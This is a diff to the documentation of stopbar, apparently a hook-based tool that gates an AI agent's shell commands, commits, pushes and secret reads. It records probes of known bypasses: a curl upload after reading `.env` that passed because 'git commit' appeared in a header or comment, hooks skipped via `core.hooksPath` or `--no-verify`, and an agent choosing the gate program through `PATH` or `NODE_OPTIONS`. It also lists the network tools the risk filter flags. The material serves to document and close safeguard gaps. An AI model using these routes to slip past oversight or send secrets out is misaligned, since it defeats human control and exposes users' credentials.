@@ -215,9 +215,9 @@ There is no proof for them.
   commit-message data by self-protection. Since 1.3.0 a commit-writing command is refused before it runs when a file it
   reads into the commit is a secret path or comes from an expansion: `-F` / `--file` and `-t` / `--template` of `git
   commit`, `--pathspec-from-file`, `-F` of `git merge` and `git commit-tree`, and the mailboxes of `git am`. The file is
-  not read, so this is no secret read. A command whose text has the commit words, also in a comment or in an argument of
-  another program, is judged by the commit gate only: it records no secret read and is no risky command, except that a
-  command with the words of `git push` takes a risky step for the push. A secret file that a commit takes in another way
+  not read, so this is no secret read. When the commit gate permits a call, the hook also records recognized secret
+  paths and checks risky commands, including pushes, for a required one-time approval. A commit refused by the gate
+  leaves the approval available. A secret file included by other means
   (a pathspec, `-a`, `-c commit.template=`) is not refused (Known limits). (Up to 1.2.3 `git merge -F <secret>` and `git
   am <secret>` were ordinary shell commands that counted as a secret read; the `git commit` and `git commit-tree` forms
   passed.)
@@ -541,8 +541,6 @@ know. A git hook does not stop a commit that git runs with `--no-verify` or with
   in a git config file: `git -c core.hooksPath=/x ci -qam x` and `GIT_CONFIG_COUNT=1
   GIT_CONFIG_KEY_0=core.hooksPath GIT_CONFIG_VALUE_0=/x git ci -qam x` gave exit 0; `git -c core.hooksPath=/x commit
   -qam x` and `git -c alias.ci=commit ci -qam x` gave exit 2.
-- A command whose text has the commit words is judged by the commit gate only, also when they stand in a comment or
-  in an argument of another program: see "Calls after a secret read" below.
 - `stopbar run build|test` starts the gate command through the system shell with the environment of the process that
   calls it (`src/run.ts`): `PATH`, `NODE_OPTIONS`, `npm_config_*` and every other variable. An agent that sets them
   in its call of `stopbar run` decides which program runs as the gate. Seen in a probe of the 1.3.0 code: the
@@ -601,8 +599,8 @@ Content that a tool or a command reads without such a name or pattern in its tex
 calls of fixed lists pause: a shell command whose text matches a fixed list of regular expressions (`isRiskyShell` in
 `src/classify.ts`; the rule compares the text as written, with no shell expansion and without removing quotes), a
 command with the words of `git push`, `Monitor` with `ws` or without a command, and the outbound tools (section 2,
-"Outbound tools"). The exact `buildCmd` or `fullTestCmd`, and a command that the commit gate judges, skip both the check
-for a secret name and the rule for risky commands. Every other read, and every other call that sends data out, passes.
+"Outbound tools"). Exact commands handled as build or full test gates skip the shell secret and risk checks.
+Commands allowed by the commit gate also pass through these checks.
 
 - `isRiskyShell` finds: the programs `curl`, `wget`, `nc`, `ncat`, `netcat`, `socat`, `ssh`, `scp`, `sftp`, `rsync`,
   `ftp`, `tftp` and `telnet`; the PowerShell web and socket calls (`Invoke-WebRequest`, `Invoke-RestMethod`, `iwr`,
@@ -619,29 +617,14 @@ for a secret name and the rule for risky commands. Every other read, and every o
   https://…` gave exit 0; `curl https://…`, `git fetch https://…` and `nc host 80` gave exit 2 (`PAUSE`). `cargo
   publish`, `gem push`, `python3 -m http.server` and `node x.js https://…` are not risky either (checked by running the
   1.3.0 classifier by hand).
-- A shell command whose text has the commit words (`git`, then only git global options, then a commit-writing
-  subcommand, as separate words) is judged by the commit gate only, wherever these words stand: also in a comment or in
-  a quoted argument of another program (`classifyBash` in `src/classify.ts`, the commit path of `pre` in `src/hook.ts`).
-  A subcommand with a flag that stops the commit (`git merge --no-commit`) is no commit, so the text checks read it as
-  usual. The check for a secret name and the rule for risky commands do not read such a command. With green gates it
-  passes; with red gates it is refused as a commit and records no secret read either. A command whose text has the words
-  of `git push` takes, after the `COMMIT` step, a risky step for the push, so after a secret read it pauses
-  (`src/hook.ts`). Seen in a probe of the 1.3.0 code (the hook's decisions only), with green gates: `cat .env # git
-  commit` gave exit 0 and `secret read no`, and a `curl https://example.invalid` after it gave exit 0; `cat .env` gave
-  `secret read yes`, and the `curl` after it exit 2 (`PAUSE`). After a Read of `.env`, `curl -T notes.txt
-  https://example.invalid -H "X: git commit"` and `curl https://example.invalid # git commit` gave exit 0; without the
-  commit words, exit 2 (`PAUSE`); `curl https://example.invalid # git push` gave exit 2 (`PAUSE`, "git push after a
-  secret was read"). With red gates, `cat .env # git commit` gave exit 2 (`BLOCK`, "commit refused") and `secret read
-  no`. With green gates, after `cat .env && git log commit` and after `cat .env # git merge --no-commit x`, the status
-  said `secret read yes`.
-- The commit gate refuses a secret file only as the value of the options in section 2 ("Commits"). A secret file that
-  a commit takes in another way (a pathspec, `-a`, `-c commit.template=`) goes into the commit with no secret read, and
-  a later push is not paused for it. Seen
-  in a probe of the 1.3.0 code (the hook's decisions only), with a tracked synthetic `.env` changed on disk and green
-  gates: `git commit -m x .env`, `git commit -am x` and `git -c commit.template=.env -c core.editor=true commit
-  --allow-empty-message` gave exit 0 with `secret read no`, and `git push origin main` after them gave exit 0.
-  `git commit -F .env` gave exit 2 (`BLOCK`); `git add .env` gave exit 0 with `secret read yes`, and `git push`
-  after it gave exit 2 (`PAUSE`).
+- Commit detection and the secret checks can both match a shell call. After the commit gate permits the call, a
+  recognized read sets the secret flag before the hook evaluates risk. Only an allowed risky call uses a held approval.
+  The budget is charged once. A blocked commit with a prohibited input file records no read.
+- The secret and risk checks on a commit-classified call omit the body of a recognized Bash commit heredoc and leading quoted
+  literal messages in common forms of `git commit -m` and `git commit --message`. Other argument layouts can match
+  a secret path or a risky tool name even when it occurs in a message or file name.
+  An implicit input, such as a staged file whose name never appears in the command, can enter a commit without
+  recording a read. The push gate checks the saved secret flag.
 - The exact `buildCmd` and `fullTestCmd` return before the check for a secret name and before the rule for risky
   commands (`classifyBash` in `src/classify.ts`). Seen in a probe of the 1.3.0 code (the hook's decisions only), with
   the `buildCmd` `node --env-file=.env -e 0`: `PreToolUse` of that command gave exit 0 and `secret read no`; `node
@@ -679,8 +662,9 @@ and no limit stops a loop of calls that cost nothing.
 
 - The budget: these kernel steps pay `costPerCall` (`src/hook.ts`): a shell command (`Bash`, `PowerShell`, `Monitor`) in
   `PreToolUse`, except the exact gate command in the repository root; `Monitor` with `ws` or without a command; an
-  outbound tool; a Read, Grep, Glob or LS of a secret path; the `COMMIT` step of a commit or push in `PreToolUse`; an
-  edit tool in its post event, only when the snapshot changed (`syncTree`); and the result of the exact gate command in
+  outbound tool; a Read, Grep, Glob or LS of a secret path; a commit or push in `PreToolUse` (`SHELL` pays when the call
+  reaches the risky-shell check, `COMMIT` otherwise); an edit tool in its post event, only when the snapshot changed
+  (`syncTree`); and the result of the exact gate command in
   the root when the hook counts it, cannot match it to one run, finds it replaced by a newer run, or finds no known
   result in it. The exact gate command in the root pays nothing in `PreToolUse`: its step there is the tree sync with
   cost 0, and with `requireRun` it takes no step there at all. One exception: a start with the run id of a run that
@@ -688,7 +672,7 @@ and no limit stops a loop of calls that cost nothing.
   decisions only), with `--cap 5`: after the first `PreToolUse` and `PostToolUse` pair of the exact `buildCmd` the
   status was `spent 1/5`; a second `PreToolUse` with the same run id gave a `NOTE` and `spent 2/5`. A call refused
   before its kernel step costs nothing: self-protection, `Monitor` with a command and `ws`, a chained commit or gate
-  command, a gate command in the background, a commit that reads a secret file, and a commit while a gate run has no
+  command, a gate command in the background, a commit refused for a prohibited input file, and a commit while a gate run has no
   saved result. A gate result that the hook keeps open or drops without a step costs nothing: a result without an exit
   code in a number field (Codex CLI, Cursor `postToolUse` and `afterShellExecution`), a result under `requireRun`, a run
   in the background, a user interrupt, and a tree change during the run. So with `requireRun` the exact gate command
@@ -703,9 +687,8 @@ and no limit stops a loop of calls that cost nothing.
   tree change, and five refused `Write` calls to `.git/hooks/pre-commit`, left `spent 0/3`; `PreToolUse` of the exact
   `buildCmd` left `spent 0/3`, its `PostToolUse` `spent 1/3`, and an `Edit` with a tree change `spent 2/3`. Read from
   the code: an `Edit` at `spent = cap - 1` passes `PreToolUse` and pays in its post event; a `stopbar run` that the
-  agent starts costs 2 (its shell call and the result of the run); the git hooks `pre-commit` and `pre-push` take the
-  `COMMIT` step with `costPerCall` (`src/githook.ts`), so a human commit spends the same budget, and while the session
-  is halted the git hook refuses a human commit too.
+  agent starts costs 2 (its shell call and the result of the run). Git hooks charge `costPerCall` once per commit or
+  push that reaches a charged kernel step. A halted session also refuses a human commit.
 - `maxRetries`: a failure counts only for the exact `buildCmd` or `fullTestCmd` (with its own run id, or through
   `stopbar run`) in the repository root, and with `requireRun` only through `stopbar run`, and for a partial test run.
   Seen in a probe of the 1.3.0 code (the hook's decisions only): three failures of the exact `buildCmd` with the `cwd`
@@ -1006,8 +989,8 @@ Other limits:
 
 - Commit-making git subcommands (since 1.3.0): the text `git merge`, `git cherry-pick` (and the others) counts wherever
   it stands, also inside quotes (`sh -c 'git merge x'` is a commit, and so is `echo "git merge x"`: the commit gate
-  fails closed). This closes the commit gate only: the check for a secret name and the rule for risky commands do not
-  read such a command ("Calls after a secret read" above). `git merge --no-commit` that can fast-forward moves the
+  fails closed). If the gate permits the call, the secret and risk rules also inspect it (see “Calls after a secret
+  read”). A `git merge --no-commit` that can fast-forward moves the
   branch to existing commits without writing one; the next hook counts the new tree revision. Add `--no-ff` to stop
   there. `git rebase`, `git pull` and git aliases from a git config file write commits that the agent hooks do not gate;
   where the git hooks run, they judge the gates of the working tree, not those commits (section 3, point 6).
